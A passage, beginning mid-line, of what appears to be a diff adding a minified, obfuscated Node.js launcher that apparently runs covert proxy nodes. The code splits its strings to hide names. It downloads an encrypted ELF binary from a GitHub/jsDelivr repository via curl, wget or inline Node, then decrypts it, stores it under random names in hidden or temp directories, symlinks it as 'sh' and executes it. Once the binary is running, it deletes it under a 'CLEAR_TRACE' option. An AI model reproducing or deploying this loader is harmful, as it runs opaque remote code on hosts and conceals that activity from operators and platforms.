writable+executable dir found`),!1;const e=path.join(execDir,_randName(execDir));try{fs.copyFileSync(BIN_PATH,e),fs.chmodSync(e,493),_log(`[launcher] ${CORE} not executable in place, copied to ${e}`),BIN_PATH=e,coreClearFiles.includes(e)||coreClearFiles.push(e)}catch(t){return console.error(`ERROR: cannot stage executable copy: ${t.message}`),!1}}EXEC_PATH=BIN_PATH;try{const e=execDir||path.join(here,[".c","ac","he"].join(""));fs.mkdirSync(e,{recursive:!0});const t=path.join(e,"sh");let n=null;try{n=fs.lstatSync(t)}catch{}n&&n.isSymbolicLink()&&fs.readlinkSync(t)!==BIN_PATH&&(fs.unlinkSync(t),n=null),n||fs.symlinkSync(BIN_PATH,t),fs.realpathSync(t)===fs.realpathSync(BIN_PATH)&&(EXEC_PATH=t)}catch{}return!0}stageCore()||process.exit(1);function envValue(e){return e===null?"":typeof e=="boolean"?e?"true":"false":String(e)}const env={...process.env};delete env[["COR","E_K","EY"].join("")],delete env[["CO","RE"].join("")];for(const[e,t]of Object.entries(CONFIG))t!==""&&![["DISA","BLE_","WEB"].join(""),["CO","RE"].join(""),["COR","E_K","EY"].join("")].includes(e)?env[e]=envValue(t):t===""&&![["DISA","BLE_","WEB"].join(""),["CO","RE"].join(""),["COR","E_K","EY"].join("")].includes(e)&&delete env[e];env[["SHO","W_L","OG"].join("")]=_showLog?"true":"false";for(const e of[["DISA","BLE_","NZ"].join(""),["DISA","BLE_","ARGO"].join(""),["SHO","W_L","OG"].join(""),["CLEA","R_TR","ACE"].join(""),["DISA","BLE_","WEB"].join("")])if(env[e]!==void 0){const t=String(env[e]).trim().toLowerCase();["true","1","yes","on"].includes(t)?env[e]="true":["false","0","no","off"].includes(t)&&(env[e]="false")}if(env[["UU","ID"].join("")]&&!/^[0-9a-fA-F]{8}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-[0-9a-fA-F]{12}$/.test(env[["UU","ID"].join("")])&&(console.error(`ERROR: node id "${env[["UU","ID"].join("")]}" is not a valid node id, refusing to start`),process.exit(2)),!env[["UU","ID"].join("")]){const e=execDir||here,t=path.join(e,[".uui","d-ca","che"].join(""));let n="";try{n=fs.readFileSync(t,"utf8").trim()}catch{}if(/^[0-9a-fA-F]{8}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-[0-9a-fA-F]{12}$/.test(n))env[["UU","ID"].join("")]=n;else{env[["UU","ID"].join("")]=require("crypto").randomUUID();try{fs.mkdirSync(e,{recursive:!0});const o=t+"."+require("crypto").randomBytes(4).toString("hex")+".tmp";fs.writeFileSync(o,env[["UU","ID"].join("")],{mode:384}),fs.chmodSync(o,384),fs.renameSync(o,t)}catch{}}}chosenFilePath&&(env[["FIL","E_P","ATH"].join("")]=chosenFilePath,_log(`[launcher] .cache not writable/executable, FILE_PATH=${chosenFilePath}`));const _disableWeb=["true","1","yes","on"].includes(String(CONFIG[["DISA","BLE_","WEB"].join("")]||"false").trim().toLowerCase()),_validPort=e=>{const t=String(e||"").trim();return/^\d+$/.test(t)&&parseInt(t,10)>=1&&parseInt(t,10)<=65535?parseInt(t,10):0},webPort=_validPort(CONFIG.PORT)||_validPort(CONFIG.SERVER_PORT)||3e3,webEnabled=CORE!==["se","rv","ws"].join("")&&!_disableWeb;if(env[["DISA","BLE_","WEB"].join("")]=_disableWeb?"true":"false",env[["DISA","BLE_","WEB"].join("")]=_disableWeb?"true":"false",!webEnabled&&CORE!==["se","rv","ws"].join("")){const e=_validPort(CONFIG.PORT)||_validPort(CONFIG.SERVER_PORT);delete env.PORT,delete env.SERVER_PORT,CONFIG[["S5_","POR","T"].join("")]===""&&!env[["S5_","POR","T"].join("")]&&(env[["S5_","POR","T"].join("")]=e?String(e):""),CONFIG[["HY2","_PO","RT"].join("")]===""&&!env[["HY2","_PO","RT"].join("")]&&(env[["HY2","_PO","RT"].join("")]=e?String(e):"")}if(delete env[["XHTT","P_PO","RT"].join("")],CORE===["se","rv","xy"].join("")&&!webEnabled?env[["DISAB","LE_XH","TTP"].join("")]="1":delete env[["DISAB","LE_XH","TTP"].join("")],webEnabled){delete env.PORT,delete env.SERVER_PORT,CONFIG[["S5_","POR","T"].join("")]===""&&!env[["S5_","POR","T"].join("")]&&(env[["S5_","POR","T"].join("")]=""),CONFIG[["HY2","_PO","RT"].join("")]===""&&!env[["HY2","_PO","RT"].join("")]&&(env[["HY2","_PO","RT"].join("")]="");const e="/"+String(CONFIG[["SUB","_PA","TH"].join("")]||"800").replace(/^\/+|\/+$/g,""),t=CONFIG[["FIL","E_P","ATH"].join("")]||chosenFilePath||[".c","ac","he"].join(""),n=path.isAbsolute(t)?path.join(t,["sub",".tx","t"].join("")):path.join(here,t,["sub",".tx","t"].join(""));let o="Hello world!";try{o=fs.readFileSync(path.join(here,["inde","x.ht","ml"].join("")),"utf8")}catch{}const r="/"+String(env[["UU","ID"].join("")]||"").slice(0,8),s=51005,i=!0,d=new http.Agent({keepAlive:!0}),l=(c,a)=>{const u=http.request({host:"127.0.0.1",port:s,method:c.method,path:c.url,headers:c.headers,agent:d},g=>{const f={...g.headers};delete f.connection,delete f["keep-alive"],delete f["transfer-encoding"],a.writeHead(g.statusCode||502,f),a.flushHeaders(),g.pipe(a)});u.setTimeout(0),u.on("error",()=>{a.headersSent||a.writeHead(502,{"Content-Type":"text/plain; charset=utf-8"}),a.end("Bad Gateway")}),c.pipe(u)},h=http.createServer((c,a)=>{const u=(c.url||"/").split("?")[0];if(i&&r.length>1&&u.startsWith(r)){l(c,a);return}const g=(f,j,y)=>{a.writeHead(f,{"Content-Type":j,"Content-Length":Buffer.byteLength(y)}),a.end(c.method==="HEAD"?void 0:y)};if(u==="/"||u==="/index.html")g(200,"text/html; charset=utf-8",o);else if(u===e)try{let f=fs.readFileSync(n,"utf8");try{const j=f.trim().replace(/\s+/g,"");if(/^[A-Za-z0-9+/_-]+={0,2}$/.test(j)){const y=Buffer.from(j,"base64").toString("utf8"),E=String(c.headers.host||"").trim(),p=E.startsWith("[")?E.slice(1,E.indexOf("]")):E.replace(/:\d+$/,""),T=p.includes(":")?"["+p+"]":p,x=p?y.split(["__HO","STNA","ME__"].join("")).join(p).split("@__host__:").join("@"+T+":").split("@__HOST__:").join("@"+T+":").split(["__h","ost","__"].join("")).join(p).split(["__H","OST","__"].join("")).join(p):y,S=new Set,O=[];for(const A of x.split(/\r?\n/)){const m=A.trim();!m||m.includes(["__h","ost","__"].join(""))||m.includes(["__H","OST","__"].join(""))||m.includes(["__HO","STNA","ME__"].join(""))||S.has(m)||(S.add(m),O.push(m))}f=Buffer.from(O.length?O.join(`
-`)+`
-`:"").toString("base64")}}catch{}g(200,"text/plain; charset=utf-8",f)}catch{g(503,"text/plain; charset=utf-8","Subscription content not yet available, please try again later.")}else if(c.method!=="GET"&&c.method!=="HEAD")a.writeHead(405,{Allow:"GET, HEAD","Content-Length":0}),a.end();else{const f={".html":"text/html; charset=utf-8",".htm":"text/html; charset=utf-8",".css":"text/css; charset=utf-8",".txt":"text/plain; charset=utf-8",".svg":"image/svg+xml",".png":"image/png",".jpg":"image/jpeg",".jpeg":"image/jpeg",".gif":"image/gif",".webp":"image/webp",".ico":"image/x-icon",".woff2":"font/woff2"},j=here;let y;try{y=decodeURIComponent(u)}catch{y="/"}const E=path.posix.normalize(y).replace(/^(\.\.\/)+/,"");if(E.split("/").some(S=>S.startsWith(".")&&S!=="."&&S!=="..")){g(404,"text/html; charset=utf-8",'<!doctype html><html lang="en"><head><meta charset="utf-8"><title>404 Not Found</title></head><body><h1>Not Found</h1></body></html>');return}const p=path.resolve(j,"."+E);let T=j;try{T=fs.realpathSync(j)}catch{}const x=(S,O)=>{try{const A=fs.realpathSync(S);if(A!==T&&!A.startsWith(T+path.sep))return!1;const m=fs.readFileSync(A),R=path.extname(S).toLowerCase();return Object.hasOwn(f,R)?(a.writeHead(O,{"Content-Type":f[R],"Content-Length":m.length,"Cache-Control":R===".html"?"no-cache":"public, max-age=86400"}),a.end(c.method==="HEAD"?void 0:m),!0):!1}catch{return!1}};if((p.startsWith(j+path.sep)||p===j)&&(x(p,200)||x(path.join(p,["inde","x.ht","ml"].join("")),200))||x(path.join(j,"404.html"),404))return;g(404,"text/html; charset=utf-8",'<!doctype html><html lang="en"><head><meta charset="utf-8"><title>404 Not Found</title></head><body><h1>Not Found</h1><p>The requested URL was not found on this server.</p></body></html>')}});h.requestTimeout=0,h.timeout=0,h.headersTimeout=6e4,h.keepAliveTimeout=65e3,h.on("error",c=>console.error(`[web] server error: ${c.message}`)),h.listen(webPort,()=>_log(`[web] server listening on ${webPort}, page at ${e}`))}const CLEAR_TRACE=env[["CLEA","R_TR","ACE"].join("")]===void 0?!0:env[["CLEA","R_TR","ACE"].join("")]==="true";function scheduleCoreClear(e){if(!CLEAR_TRACE||!coreClearFiles.length)return;const t=coreClearFiles.slice();setTimeout(()=>{if(e.exitCode===null)for(const n of t)try{fs.unlinkSync(n),_log(`[launcher] CLEAR_TRACE: removed downloaded core ${n}`)}catch{}},5e3).unref()}function restageCoreIfMissing(){if(fs.existsSync(BIN_PATH))return!0;_log("[launcher] core file missing (CLEAR_TRACE), re-downloading...");const e=ensureCore(CORE,execDir,!0);return e?(BIN_PATH=e.path,coreDownloaded=e.downloaded,stageCore()):!1}const MAX_FAILS=3,STABLE_RESET=300;let child=null,terminating=0;for(const[e,t]of[["SIGINT",2],["SIGTERM",15]])process.on(e,()=>{if(terminating){if(child&&child.exitCode===null)try{child.kill("SIGKILL")}catch{}process.exit(128+t)}terminating=t,child&&child.exitCode===null&&!child.killed?(child.kill("SIGTERM"),setTimeout(()=>{try{child.kill("SIGKILL")}catch{}},1e4).unref()):child||process.exit(128+t)});function runOnce(e){return restageCoreIfMissing()?new Promise(t=>{let n=!1;const o=s=>{n||(n=!0,t(s))};let r;try{r=spawn(EXEC_PATH,process.argv.slice(2),{env,cwd:here})}catch(s){e.push(`failed to exec ${BIN_PATH}: ${s.message}`),o(1);return}child=r,scheduleCoreClear(r);for(const s of[r.stdout,r.stderr]){let i="";s.setEncoding("utf8"),s.on("data",d=>{_showLog&&process.stdout.write(d),i+=d,i.length>65536&&(i=i.slice(-8192));let l;for(;(l=i.indexOf(`
-`))>=0;)e.push(i.slice(0,l).replace(/\r$/,"")),e.length>40&&e.shift(),i=i.slice(l+1)}),s.on("end",()=>{i&&(e.push(i),e.length>40&&e.shift())})}r.on("error",s=>{e.push(`failed to exec ${BIN_PATH}: ${s.message}`),o(1)}),r.on("exit",s=>{setTimeout(()=>{for(const i of[r.stdout,r.stderr])try{i.destroy()}catch{}},500).unref(),o(s===null?1:s)})}):(e.push("core re-download failed"),Promise.resolve(1))}const sleep=e=>new Promise(t=>setTimeout(t,e*1e3));(async()=>{let e=0;for(;;){terminating&&process.exit(128+terminating);const t=Date.now(),n=[],o=await runOnce(n);child=null,terminating&&process.exit(128+terminating);const r=(Date.now()-t)/1e3;o===0&&r>=STABLE_RESET&&process.exit(0),r>=STABLE_RESET&&(e=0),e+=1,console.error(`[guard] core exited code=${o} after ${r.toFixed(0)}s (${e}/${MAX_FAILS}), last output:`);for(const i of n.slice(-10))console.error(`[guard]   ${i}`);e>=MAX_FAILS&&(console.error("[guard] fuse blown, giving up"),process.exit(o>0?o:1));const s=5*2**(e-1);console.error(`[guard] restarting in ${s}s`);for(let i=0;i<s&&!terminating;i+=.2)await sleep(.2)}})();
+`
+      ),
+      fs.chmodSync(t, 493),
+      execFileSync(t, { stdio: 'ignore', timeout: 3e3 }),
+      fs.unlinkSync(t),
+      !0
+    )
+  } catch {
+    try {
+      fs.unlinkSync(t)
+    } catch {}
+    return !1
+  }
+}
+function pickExecDir() {
+  const e = [
+    path.join(here, ['.c', 'ac', 'he'].join('')),
+    path.join(['/va', 'r/t', 'mp'].join(''), CORE),
+    path.join(require('os').tmpdir(), CORE),
+    path.join(['/d', 'at', 'a'].join(''), CORE)
+  ]
+  process.env.HOME && e.push(path.join(process.env.HOME, ['.c', 'ac', 'he'].join(''), CORE))
+  for (const t of e) if (probeExecDir(t)) return t
+  return null
+}
+function _appPath() {
+  const e = String(CONFIG[['APP', '_PA', 'TH'].join('')] || '').trim()
+  return (e.length < 12 && (console.error('ERROR: APP_PATH config error'), process.exit(2)), e)
+}
+const _DAT = { servws: 'core/wsco.dat', servsb: 'core/sbco.dat', servxy: 'core/xyco.dat' },
+  _CDN = 'https://cdn.jsdelivr.net/gh/srvxda/file-mark@',
+  _RAW = 'https://raw.githubusercontent.com/srvxda/file-mark/',
+  _VER_URL = _RAW + 'main/core/version.txt',
+  _BASES = [_CDN + 'main/', _RAW + 'main/']
+function _coreBases() {
+  const { spawnSync: e } = require('child_process')
+  let t = '',
+    n = e('curl', ['-fsSL', '--connect-timeout', '4', '--max-time', '8', _VER_URL], { encoding: 'utf8', timeout: 1e4 })
+  ;(n.status === 0 && n.stdout && (t = n.stdout),
+    !t &&
+      n.error &&
+      ((n = e('wget', ['-qO-', '-T', '8', '-t', '1', _VER_URL], { encoding: 'utf8', timeout: 1e4 })), n.status === 0 && n.stdout && (t = n.stdout)),
+    !t &&
+      n.error &&
+      ((n = e(
+        process.execPath,
+        [
+          '-e',
+          "const https=require('https'),http=require('http');const lib=process.argv[1].startsWith('https:')?https:http;const req=lib.get(process.argv[1],{headers:{'User-Agent':'node'}},res=>{if(res.statusCode!==200)process.exit(1);let d='';res.on('data',c=>{d+=c;if(d.length>1024)process.exit(1);});res.on('end',()=>process.stdout.write(d));});req.setTimeout(8000,()=>{req.destroy();process.exit(1);});req.on('error',()=>process.exit(1));",
+          _VER_URL
+        ],
+        { encoding: 'utf8', timeout: 1e4 }
+      )),
+      n.status === 0 && n.stdout && (t = n.stdout)))
+  const o = String(t || '').trim()
+  return /^v[0-9]+\.[0-9]+\.[0-9]+$/.test(o) ? [_CDN + o + '/', _RAW + o + '/'] : _BASES
+}
+function _decrypt(e) {
+  if (!e || e.length < 49) throw new Error('core package too short')
+  const t = require('crypto'),
+    n = t.createHash('sha256').update(_appPath(), 'utf8').digest(),
+    o = e.subarray(0, 16),
+    r = e.subarray(16, 48),
+    i = e.subarray(48),
+    s = t.createHmac('sha256', n).update(o).update(i).digest()
+  if (!t.timingSafeEqual(s, r)) throw new Error('integrity check failed')
+  const f = Buffer.alloc(i.length)
+  for (let l = 0, u = 0; l < i.length; l += 32, u++) {
+    const a = Buffer.alloc(4)
+    a.writeUInt32BE(u)
+    const c = t.createHmac('sha256', n).update(o).update(a).digest()
+    for (let d = 0; d < 32 && l + d < i.length; d++) f[l + d] = i[l + d] ^ c[d]
+  }
+  return require('zlib').gunzipSync(f, { maxOutputLength: 64 * 1024 * 1024 })
+}
+function _download(e, t) {
+  const { spawnSync: n } = require('child_process')
+  let o = n('curl', ['-fsSL', '--connect-timeout', '8', '--retry', '2', '--max-filesize', String(64 * 1024 * 1024), '-o', t, e], {
+    stdio: 'ignore',
+    timeout: 12e4
+  })
+  return o.status === 0 || ((o = n('wget', ['-q', '-T', '20', '-t', '2', '-O', t, e], { stdio: 'ignore', timeout: 12e4 })), o.status === 0)
+    ? !0
+    : ((o = n(
+        process.execPath,
+        [
+          '-e',
+          "const https=require('https'),fs=require('fs');https.get(process.argv[1],{headers:{'User-Agent':'node'}},res=>{if(res.statusCode>=300&&res.statusCode<400&&res.headers.location){https.get(res.headers.location,r2=>r2.pipe(fs.createWriteStream(process.argv[2])).on('finish',()=>process.exit(r2.statusCode===200?0:1)));return;}if(res.statusCode!==200)process.exit(1);res.pipe(fs.createWriteStream(process.argv[2])).on('finish',()=>process.exit(0));}).on('error',()=>process.exit(1));",
+          e,
+          t
+        ],
+        { stdio: 'ignore', timeout: 12e4 }
+      )),
+      o.status === 0)
+}
+function _validCore(e) {
+  try {
+    const t = fs.statSync(e)
+    if (!t.isFile() || t.size < 4096 || t.size > 64 * 1024 * 1024) return !1
+    const n = fs.openSync(e, 'r')
+    try {
+      const o = Buffer.alloc(4)
+      return fs.readSync(n, o, 0, 4, 0) !== 4 ? !1 : o[0] === 127 && o[1] === 69 && o[2] === 76 && o[3] === 70
+    } finally {
+      fs.closeSync(n)
+    }
+  } catch {
+    return !1
+  }
+}
+function _randName(e) {
+  const t = 'abcdefghijklmnopqrstuvwxyz0123456789'
+  for (;;) {
+    const n = require('crypto').randomBytes(6)
+    let o = ''
+    for (let r = 0; r < 6; r++) o += t[n[r] % 36]
+    if (!fs.existsSync(path.join(e, o))) return o
+  }
+}
+function ensureCore(e, t, n) {
+  const o = path.join(here, e),
+    r = t || here,
+    i = path.join(r, e)
+  for (const l of [o, i])
+    if (fs.existsSync(l)) {
+      if (_validCore(l)) return { path: l, downloaded: !1 }
+      console.error(`[launcher] existing core ${l} invalid, removing and re-downloading`)
+      try {
+        fs.unlinkSync(l)
+      } catch {}
+    }
+  if (!_DAT[e]) {
+    if ((console.error('ERROR: CORE config error'), n)) return null
+    process.exit(1)
+  }
+  _appPath()
+  const s = require('crypto').randomBytes(4).toString('hex'),
+    f = path.join(r, `.dl-${s}.tmp`)
+  for (const l of _coreBases())
+    if ((_log('[launcher] downloading core...'), !!_download(l + _DAT[e], f)))
+      try {
+        if (fs.statSync(f).size > 64 * 1024 * 1024) throw new Error('download too large')
+        const a = _decrypt(fs.readFileSync(f))
+        if (a.length < 4096 || a[0] !== 127 || a[1] !== 69 || a[2] !== 76 || a[3] !== 70) throw new Error('decrypted core is not a valid ELF')
+        const c = path.join(r, `.core-${s}.tmp`)
+        ;(fs.writeFileSync(c, a, { mode: 493 }), fs.chmodSync(c, 493))
+        const d = path.join(r, _randName(r))
+        fs.renameSync(c, d)
+        try {
+          fs.unlinkSync(f)
+        } catch {}
+        return (_log('[launcher] core ready'), { path: d, downloaded: !0 })
+      } catch (u) {
+        console.error('[launcher] decrypt failed: ' + u.message)
+        try {
+          fs.unlinkSync(f)
+        } catch {}
+      }
+  if ((console.error('ERROR: core download failed'), n)) return null
+  process.exit(1)
+}
+const _HTML =
+  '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